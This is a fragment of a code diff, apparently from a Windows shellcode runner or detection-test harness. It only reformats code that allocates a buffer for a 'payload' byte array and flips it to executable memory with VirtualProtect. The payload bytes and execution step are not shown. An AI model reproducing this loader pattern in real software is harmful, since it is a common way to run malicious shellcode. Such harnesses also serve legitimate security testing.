@@ -7,20 +7,18 @@ unsigned char payload[] = {
 };
 unsigned int payload_len = sizeof(payload);
 
-int main(void)
-{
+int
+main(void) {
     HANDLE h_process = NULL;
-    void *p_buffer = NULL;
+    void* p_buffer = NULL;
     DWORD cb_old_protect = 0;
 
     //////////////////////////////////////////////////////////////////////////
     // 1. Allocate memory
     //////////////////////////////////////////////////////////////////////////
     printf("[*] Test 1: VirtualAlloc\n");
-    p_buffer = VirtualAlloc(NULL, payload_len, MEM_COMMIT | MEM_RESERVE,
-                            PAGE_READWRITE);
-    if (!p_buffer)
-    {
+    p_buffer = VirtualAlloc(NULL, payload_len, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!p_buffer) {
         printf("[-] VirtualAlloc FAILED\n");
         return 1;
     }
@@ -38,9 +36,7 @@ int main(void)
     // 3. Flip protection and execute
     //////////////////////////////////////////////////////////////////////////
     printf("[*] Test 3: VirtualProtect\n");
-    if (!VirtualProtect(p_buffer, payload_len, PAGE_EXECUTE_READ,
-                        &cb_old_protect))
-    {
+    if (!VirtualProtect(p_buffer, payload_len, PAGE_EXECUTE_READ, &cb_old_protect)) {
         printf("[-] VirtualProtect FAILED\n");
         return 1;
     }
